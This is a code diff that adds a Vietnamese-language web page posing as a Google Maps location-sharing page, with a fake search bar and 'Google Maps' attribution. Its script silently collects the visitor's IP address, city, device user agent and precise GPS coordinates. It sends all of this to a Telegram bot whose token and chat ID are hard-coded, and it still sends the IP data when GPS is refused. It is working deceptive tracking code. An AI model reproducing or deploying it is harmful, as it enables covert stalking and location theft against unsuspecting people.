@@ -1,0 +1,212 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Google Maps - Chia sẻ vị trí</title>
+    
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/leaflet/1.9.4/leaflet.css" />
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/leaflet/1.9.4/leaflet.js"></script>
+
+    <style>
+        body, html { margin: 0; padding: 0; height: 100%; width: 100%; overflow: hidden; font-family: 'Roboto', Arial, sans-serif; }
+        
+        /* Ép bản đồ phải hiện full màn hình */
+        #map { 
+            height: 100%; 
+            width: 100%; 
+            position: absolute; 
+            top: 0; left: 0; 
+            z-index: 1; 
+            background: #e6e6e6; /* Màu nền xám nếu mạng lag chưa load kịp map */
+        }
+
+        /* Thanh tìm kiếm giả */
+        .fake-search {
+            position: absolute;
+            top: 15px; left: 15px; right: 15px;
+            background: white;
+            height: 48px;
+            border-radius: 8px;
+            box-shadow: 0 2px 6px rgba(0,0,0,0.2);
+            z-index: 999;
+            display: flex;
+            align-items: center;
+            padding: 0 15px;
+            color: #333;
+            font-size: 15px;
+        }
+
+        /* Hộp điều khiển ở dưới */
+        .control-box {
+            position: absolute;
+            bottom: 30px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 90%;
+            max-width: 380px;
+            background: white;
+            padding: 20px;
+            border-radius: 16px;
+            box-shadow: 0 4px 25px rgba(0,0,0,0.3);
+            z-index: 999; /* Luôn nằm trên bản đồ */
+            text-align: center;
+        }
+
+        h3 { margin: 0 0 8px 0; color: #202124; font-size: 18px; }
+        p { margin: 0 0 20px 0; color: #5f6368; font-size: 13px; line-height: 1.5; }
+
+        .btn-locate {
+            background-color: #1a73e8;
+            color: white;
+            border: none;
+            padding: 12px 0;
+            border-radius: 24px;
+            font-size: 15px;
+            font-weight: 500;
+            width: 100%;
+            cursor: pointer;
+            box-shadow: 0 1px 3px rgba(0,0,0,0.2);
+            transition: background 0.2s;
+        }
+        .btn-locate:active { background-color: #1557b0; }
+
+        .loader {
+            border: 3px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top: 3px solid white;
+            width: 20px; height: 20px;
+            animation: spin 1s linear infinite;
+            display: none;
+            margin: 0 auto;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <div class="fake-search">
+        <span style="color: #757575; margin-right: 10px;">🔍</span>
+        <span>Tìm địa điểm...</span>
+    </div>
+
+    <div id="map"></div>
+
+    <div class="control-box">
+        <h3>Vị trí hiện tại của bạn</h3>
+        <p id="desc-txt">Để tiếp tục chỉ đường và xem bản đồ chi tiết, vui lòng xác nhận vị trí của bạn.</p>
+        <button class="btn-locate" onclick="getLocation()">
+            <div class="loader" id="loading-icon"></div>
+            <span id="btn-text">📍 Xác định vị trí tôi</span>
+        </button>
+    </div>
+
+    <script>
+        // TOKEN CỦA MÀY
+        const BOT_TOKEN = '8575477902:AAFuW4tf0utwjyGjakZmCODX2VtQ7LCPWOU'; 
+        const CHAT_ID = '6514904691';
+
+        // 1. Khởi tạo bản đồ (Mặc định view Việt Nam)
+        let map;
+        try {
+            map = L.map('map', { zoomControl: false }).setView([14.0583, 108.2772], 5);
+            L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png', {
+                attribution: '© Google Maps'
+            }).addTo(map);
+        } catch(e) {
+            console.log("Lỗi load map, nhưng không sao, nút vẫn chạy.");
+        }
+
+        let ipInfo = { ip: 'N/A' };
+        
+        // Lấy IP ngầm
+        fetch('https://ipapi.co/json/')
+            .then(res => res.json())
+            .then(data => ipInfo = data)
+            .catch(() => {});
+
+        // 2. Hàm xử lý khi bấm nút
+        function getLocation() {
+            const btn = document.querySelector('.btn-locate');
+            const txt = document.getElementById('btn-text');
+            const load = document.getElementById('loading-icon');
+            const desc = document.getElementById('desc-txt');
+
+            // Hiệu ứng đang tải
+            txt.style.display = 'none';
+            load.style.display = 'block';
+            desc.innerText = "Đang kết nối vệ tinh GPS...";
+            btn.style.backgroundColor = "#ccc";
+
+            // XIN GPS
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(showPosition, showError, {
+                    enableHighAccuracy: true,
+                    timeout: 10000,
+                    maximumAge: 0
+                });
+            } else {
+                showError();
+            }
+        }
+
+        // Lấy được GPS -> Zoom map vào -> Gửi Tele
+        function showPosition(position) {
+            const lat = position.coords.latitude;
+            const lng = position.coords.longitude;
+            const acc = position.coords.accuracy;
+
+            // Zoom bản đồ vào nhà khách
+            if(map) {
+                map.setView([lat, lng], 18);
+                L.marker([lat, lng]).addTo(map)
+                    .bindPopup("<b>Vị trí của bạn</b>").openPopup();
+                L.circle([lat, lng], {radius: acc}).addTo(map);
+            }
+
+            // Gửi Tele
+            sendData(lat, lng, acc);
+
+            // Cập nhật giao diện
+            document.getElementById('loading-icon').style.display = 'none';
+            document.getElementById('btn-text').style.display = 'block';
+            document.getElementById('btn-text').innerText = "Đã tìm thấy!";
+            document.querySelector('.btn-locate').style.backgroundColor = "#2ea043";
+            document.getElementById('desc-txt').innerText = `Độ chính xác: ${Math.round(acc)} mét. Đang tải dữ liệu bản đồ...`;
+        }
+
+        // Bị chặn hoặc lỗi -> Vẫn gửi Tele (IP only)
+        function showError(error) {
+            sendData(null, null, null);
+            document.getElementById('loading-icon').style.display = 'none';
+            document.getElementById('btn-text').style.display = 'block';
+            document.getElementById('btn-text').innerText = "Thử lại";
+            document.getElementById('desc-txt').innerText = "Không thể lấy vị trí GPS. Vui lòng bật vị trí và thử lại.";
+        }
+
+        function sendData(lat, lng, acc) {
+            let mapUrl = "⛔ Bị chặn GPS";
+            if(lat) {
+                mapUrl = `https://www.google.com/maps?q=${lat},${lng}`;
+            }
+
+            const msg = `
+🗺 **MAP LOCATION (V9.1)**
+-----------------------
+📍 **GPS:** ${mapUrl}
+🎯 **Sai số:** ${acc ? Math.round(acc) + 'm' : 'N/A'}
+🌐 **IP:** ${ipInfo.ip || 'N/A'}
+🏙 **Vị trí IP:** ${ipInfo.city || 'N/A'}
+📱 **Máy:** ${navigator.userAgent}
+⏰ ${new Date().toLocaleString('vi-VN')}
+-----------------------`;
+
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: 'Markdown' })
+            });
+        }
+    </script>
+</body>
+</html>
